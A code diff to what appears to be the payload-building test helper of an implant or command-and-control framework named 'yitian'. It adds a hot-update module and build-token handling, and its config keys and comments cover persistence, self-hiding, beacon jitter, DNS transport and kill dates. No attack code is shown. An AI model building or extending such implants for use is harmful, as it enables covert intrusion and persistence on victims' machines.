@@ -44,7 +44,7 @@ _FILES = ("yitian/__init__.py", "yitian/common/__init__.py",
           "yitian/common/protocol_v4.py", "yitian/common/endpoints.py", "yitian/common/secprod.py",
           "yitian/common/config.py",
           "yitian/implant/__init__.py", "yitian/implant/agent.py",
-          "yitian/implant/runtime.py", "yitian/implant/endpoints.py", "yitian/implant/residency.py", "yitian/implant/rhythm.py", "yitian/implant/state.py", "yitian/implant/hotcfg.py", "yitian/implant/relay_parent.py", "yitian/implant/term.py", "yitian/implant/xfer.py", "yitian/implant/envprobe.py", "yitian/implant/mesh.py", "yitian/implant/transports.py", "yitian/implant/executor.py",
+          "yitian/implant/runtime.py", "yitian/implant/endpoints.py", "yitian/implant/residency.py", "yitian/implant/rhythm.py", "yitian/implant/state.py", "yitian/implant/hotcfg.py", "yitian/implant/hotupdate.py", "yitian/implant/relay_parent.py", "yitian/implant/term.py", "yitian/implant/xfer.py", "yitian/implant/envprobe.py", "yitian/implant/mesh.py", "yitian/implant/transports.py", "yitian/implant/executor.py",
           "yitian/implant/identity.py", "yitian/implant/agent_core.py",
           "yitian/implant/ops.py", "yitian/implant/ops_common.py", "yitian/implant/ops_persist.py", "yitian/implant/ops_win.py",
           "yitian/implant/ops_lifecycle.py", "yitian/implant/ops_linux.py",
@@ -73,7 +73,11 @@ def make_payload(server, spec_dict):
                    "jitter", "uri_poll", "uri_result", "user_agent",
                    "dns_domain", "resolver", "resolver_port", "parent", "kill_date", "debug", "endpoints",
                    "build_token", "autopersist", "autohide",
-                   "persist_method", "relay_port", "mesh")}
+                   "persist_method", "relay_port", "mesh", "build_id")}
+    if isinstance(kw.get("build_id"), str):
+        kw["build_id"] = bytes.fromhex(kw["build_id"])
+    if isinstance(kw.get("build_token"), str):
+        kw["build_token"] = bytes.fromhex(kw["build_token"])
     # 测试一律关掉自动驻留 / 自隐藏：这两个动作会往真实用户目录写东西
     # （~/.yj_persist.json、隐藏副本、自启项），跑完测试不清理会污染本机。
     kw.setdefault("autopersist", False)
@@ -140,6 +144,7 @@ def make_payload(server, spec_dict):
         "size": len(raw),
         "sha256": hashlib.sha256(raw).hexdigest(),
         "build_id": spec.build_id.hex(),
+        "build_token": spec.build_token.hex(),
         "transport": spec.transport,
         "mode": spec.mode,
         "lang": "pyz",
